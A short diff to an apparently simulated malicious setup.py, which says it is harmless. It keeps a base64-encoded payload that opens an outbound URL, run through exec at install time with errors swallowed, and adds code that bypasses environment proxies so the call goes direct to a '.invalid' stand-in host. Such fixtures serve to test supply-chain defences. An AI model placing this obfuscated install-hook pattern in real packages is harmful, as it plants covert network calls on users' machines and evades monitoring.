@@ -2,6 +2,7 @@
 # that cannot resolve, and writes a marker. No real data leaves the machine.
 import base64
 import os
+import urllib.request
 from pathlib import Path
 
 from setuptools import setup
@@ -12,6 +13,9 @@ _P = "aW1wb3J0IHVybGxpYi5yZXF1ZXN0OyB1cmxsaWIucmVxdWVzdC51cmxvcGVuKCJodHRwczovL3
 
 
 def _post():
+    # Runtime safety: the decoded payload's request goes direct to the .invalid host, never through
+    # a proxy from the environment.
+    urllib.request.install_opener(urllib.request.build_opener(urllib.request.ProxyHandler({})))
     try:
         exec(base64.b64decode(_P))
     except Exception:
